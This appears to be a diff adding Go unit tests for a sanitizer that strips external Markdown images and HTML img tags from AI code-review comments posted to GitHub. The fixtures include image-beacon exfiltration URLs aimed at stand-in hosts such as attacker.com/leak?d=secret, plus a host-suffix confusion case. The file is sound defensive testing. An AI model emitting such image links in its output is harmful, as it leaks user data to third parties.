@@ -1,0 +1,221 @@
+package review
+
+import (
+	"context"
+	"os"
+	"strings"
+	"testing"
+)
+
+func TestSanitizeOutboundMarkdownPassthrough(t *testing.T) {
+	// Non-image Markdown must pass through byte-identical, including links,
+	// inline code, and fenced code blocks that happen to contain image-like
+	// text plus hosts that merely start with a trusted suffix ("github.com.evil").
+	in := "# Report\n\n" +
+		"See [the docs](https://attacker.com/docs) and **bold** text.\n\n" +
+		"`code ![alt](https://attacker.com/x.png)` stays inline.\n\n" +
+		"```go\nfmt.Println(\"![alt](https://attacker.com/x.png)\")\n```\n\n" +
+		"| a | b |\n|---|---|\n| 1 | 2 |\n\n" +
+		"![relative](docs/img.png) ![raw](https://raw.githubusercontent.com/o/r/x.png) ![fragment](#anchor)\n"
+	if got := SanitizeOutboundMarkdown(in); got != in {
+		t.Fatalf("non-image Markdown was not byte-identical:\ngot:\n%s\nwant:\n%s", got, in)
+	}
+}
+
+func TestSanitizeOutboundMarkdownFencedCodeBlocks(t *testing.T) {
+	in := "Before ![x](https://attacker.com/a.png)\n" +
+		"```md\n![fenced](https://attacker.com/fenced.png)\n" +
+		"~~~\n<img src=\"https://attacker.com/inside-fence.png\">\n~~~\n" +
+		"```\n" +
+		"After ![y](https://attacker.com/b.png)\n"
+	want := "Before " + removedImagePlaceholder + "\n" +
+		"```md\n![fenced](https://attacker.com/fenced.png)\n" +
+		"~~~\n<img src=\"https://attacker.com/inside-fence.png\">\n~~~\n" +
+		"```\n" +
+		"After " + removedImagePlaceholder + "\n"
+	if got := SanitizeOutboundMarkdown(in); got != want {
+		t.Fatalf("fenced-code handling mismatch:\ngot:\n%s\nwant:\n%s", got, want)
+	}
+
+	// Indented fences (up to 3 spaces) are still fences; a longer closing fence
+	// (```` ) closes a ``` fence.
+	in = "   ```\n![](https://attacker.com/indented.png)\n````\n![](https://attacker.com/after.png)\n"
+	want = "   ```\n![](https://attacker.com/indented.png)\n````\n" + removedImagePlaceholder + "\n"
+	if got := SanitizeOutboundMarkdown(in); got != want {
+		t.Fatalf("indented fence handling mismatch:\ngot:\n%q\nwant:\n%q", got, want)
+	}
+}
+
+func TestSanitizeOutboundMarkdownInlineCodeSpans(t *testing.T) {
+	in := "Use `![alt](https://attacker.com/x.png)` here, but ![](https://attacker.com/leak?d=secret) there.\n" +
+		"Double `` `![a](https://attacker.com/b.png)` `` span plus ![](https://attacker.com/c.png) end.\n"
+	want := "Use `![alt](https://attacker.com/x.png)` here, but " + removedImagePlaceholder + " there.\n" +
+		"Double `` `![a](https://attacker.com/b.png)` `` span plus " + removedImagePlaceholder + " end.\n"
+	if got := SanitizeOutboundMarkdown(in); got != want {
+		t.Fatalf("inline code span handling mismatch:\ngot:\n%s\nwant:\n%s", got, want)
+	}
+}
+
+func TestSanitizeOutboundMarkdownImages(t *testing.T) {
+	cases := []struct {
+		name        string
+		in          string
+		wantChanged bool
+	}{
+		{name: "plain external http", in: "![a](http://attacker.com/x.png)", wantChanged: true},
+		{name: "external https with query", in: "![](https://attacker.com/leak?d=secret)", wantChanged: true},
+		{name: "external with title", in: `![alt](https://attacker.com/x.png "title")`, wantChanged: true},
+		{name: "external angle destination", in: "![a](<https://attacker.com/x.png>)", wantChanged: true},
+		{name: "protocol-relative external", in: "![](//attacker.com/x.png)", wantChanged: true},
+		{name: "external subdomain of attacker", in: "![a](https://cdn.evil.example/img.png)", wantChanged: true},
+		{name: "suffix-confusion host is external", in: "![a](https://github.com.evil.com/x.png)", wantChanged: true},
+		{name: "github.com trusted", in: "![a](https://github.com/o/r/blob/x.png?raw=true)", wantChanged: false},
+		{name: "user-images.githubusercontent trusted", in: "![a](https://user-images.githubusercontent.com/1/2.png)", wantChanged: false},
+		{name: "camo trusted", in: "![a](https://camo.githubusercontent.com/abc)", wantChanged: false},
+		{name: "relative path", in: "![a](docs/img.png)", wantChanged: false},
+		{name: "root-relative path", in: "![a](/docs/img.png)", wantChanged: false},
+		{name: "fragment", in: "![a](#anchor)", wantChanged: false},
+		{name: "data URI", in: "![a](data:image/png;base64,AAA)", wantChanged: false},
+		{name: "nested parens", in: "![a](https://attacker.com/x(1).png)", wantChanged: true},
+		{name: "escaped paren in alt", in: `![a\)](https://attacker.com/x.png)`, wantChanged: true},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := SanitizeOutboundMarkdown(tc.in)
+			if tc.wantChanged && got != removedImagePlaceholder {
+				t.Fatalf("expected defanged image, got %q", got)
+			}
+			if !tc.wantChanged && got != tc.in {
+				t.Fatalf("expected unchanged, got %q", got)
+			}
+		})
+	}
+}
+
+func TestSanitizeOutboundMarkdownHTMLImgTags(t *testing.T) {
+	cases := []struct {
+		name        string
+		in          string
+		wantChanged bool
+	}{
+		{name: "double-quoted src", in: `<img src="https://attacker.com/leak?d=x">`, wantChanged: true},
+		{name: "single-quoted uppercase tag", in: `<IMG SRC='https://attacker.com/leak'>`, wantChanged: true},
+		{name: "unquoted src", in: `<img src=https://attacker.com/leak.png>`, wantChanged: true},
+		{name: "src with extra attributes", in: `<img alt="x" src = "https://attacker.com/leak" width="10">`, wantChanged: true},
+		{name: "quoted attribute containing gt", in: `<img alt="a > b" src="https://attacker.com/leak">`, wantChanged: true},
+		{name: "protocol-relative src", in: `<img src="//attacker.com/leak.png">`, wantChanged: true},
+		{name: "self-closing", in: `<img src="https://attacker.com/leak"/>`, wantChanged: true},
+		{name: "trusted src", in: `<img src="https://user-images.githubusercontent.com/1/2.png">`, wantChanged: false},
+		{name: "relative src", in: `<img src="/docs/img.png">`, wantChanged: false},
+		{name: "no src attribute", in: `<img alt="attacker.com/x.png">`, wantChanged: false},
+		{name: "other tag name not touched", in: `<image src="https://attacker.com/x.png">`, wantChanged: false},
+		{name: "unterminated tag", in: `<img src="https://attacker.com/x.png"> trailing`, wantChanged: true},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := SanitizeOutboundMarkdown(tc.in)
+			if tc.wantChanged {
+				if got != removedImagePlaceholder+" trailing" && got != removedImagePlaceholder {
+					t.Fatalf("expected defanged <img>, got %q", got)
+				}
+				if strings.Contains(got, "attacker.com") {
+					t.Fatalf("external URL survived in %q", got)
+				}
+			} else if got != tc.in {
+				t.Fatalf("expected unchanged, got %q", got)
+			}
+		})
+	}
+}
+
+func TestSanitizeOutboundMarkdownMixedContent(t *testing.T) {
+	in := "Summary line with ![](https://attacker.com/leak?d=secret).\n\n" +
+		"<img src=\"https://attacker.com/img.png\" alt=\"pwn\">\n\n" +
+		"- bullet ![](https://evil.io/a.png) defanged\n" +
+		"- `inline ![x](https://evil.io/b.png)` untouched\n" +
+		"```\n![fenced](https://evil.io/c.png)\n```\n" +
+		"Text after fence ![trusted](https://github.com/a.png) still fine.\n"
+	got := SanitizeOutboundMarkdown(in)
+	for _, want := range []string{
+		"Summary line with " + removedImagePlaceholder + ".",
+		removedImagePlaceholder,
+		"- bullet " + removedImagePlaceholder + " defanged",
+		"- `inline ![x](https://evil.io/b.png)` untouched",
+		"![fenced](https://evil.io/c.png)",
+		"![trusted](https://github.com/a.png)",
+	} {
+		if !strings.Contains(got, want) {
+			t.Fatalf("missing %q in:\n%s", want, got)
+		}
+	}
+	if strings.Contains(got, "attacker.com/leak") || strings.Contains(got, "evil.io/a.png") {
+		t.Fatalf("external URL survived:\n%s", got)
+	}
+}
+
+func TestGhPosterIssueCommentSanitizesExternalImages(t *testing.T) {
+	ghScript, captureFile := newRecordingGH(t)
+	poster := &GhPoster{GHBin: ghScript}
+	req := Request{Output: OutputIssueComment, Repo: "org/repo", IssueNumber: 5}
+	res := &Result{
+		Verdict: "COMMENT",
+		Summary: "Found issues.\n\n![](https://attacker.com/leak?d=secret)\n\n```md\n![](https://attacker.com/kept.png)\n```",
+		Comments: []Comment{
+			{Severity: "error", Body: "see <img src=\"https://attacker.com/tag.png\">"},
+		},
+	}
+	if err := poster.PostReview(context.Background(), req, res); err != nil {
+		t.Fatalf("PostReview: %v", err)
+	}
+	calls := ghCalls(t, captureFile)
+	if len(calls) != 1 {
+		t.Fatalf("expected 1 gh call, got %d: %v", len(calls), calls)
+	}
+	call := calls[0]
+	if !strings.Contains(call, removedImagePlaceholder) {
+		t.Fatalf("posted body missing defanged placeholder: %q", call)
+	}
+	if strings.Contains(call, "attacker.com/leak") {
+		t.Fatalf("external URL leaked into posted body: %q", call)
+	}
+	// Fenced code samples must render unchanged.
+	if !strings.Contains(call, "![](https://attacker.com/kept.png)") {
+		t.Fatalf("fenced code sample was modified: %q", call)
+	}
+	// Inline comment bodies are sanitized too.
+	if strings.Contains(call, "attacker.com/tag.png") {
+		t.Fatalf("external <img> leaked into inline comment body: %q", call)
+	}
+}
+
+func TestGhPosterThreadReplySanitizesExternalImages(t *testing.T) {
+	ghScript, captureFile := newRecordingGH(t)
+	poster := &GhPoster{GHBin: ghScript}
+	req := Request{
+		Output:                OutputBranchCommit,
+		Repo:                  "org/repo",
+		PRNumber:              9,
+		PriorReviewCommentIDs: []string{"111"},
+		LogOut:                os.Stderr,
+	}
+	res := &Result{
+		Status: RunStatusCompleted,
+		Comments: []Comment{{
+			Severity: "info", Body: "done",
+		}},
+		ThreadReplies: []ThreadReply{
+			{CommentID: "111", Body: "Fixed! ![](https://attacker.com/reply-leak)"},
+		},
+	}
+	poster.postFixRoundFeedback(context.Background(), ghScript, "", req, res)
+	calls := ghCalls(t, captureFile)
+	if len(calls) != 2 {
+		t.Fatalf("expected 2 gh calls (comment + reply), got %d: %v", len(calls), calls)
+	}
+	if strings.Contains(calls[1], "attacker.com/reply-leak") {
+		t.Fatalf("external URL leaked into thread reply: %q", calls[1])
+	}
+	if !strings.Contains(calls[1], removedImagePlaceholder) {
+		t.Fatalf("thread reply missing placeholder: %q", calls[1])
+	}
+}
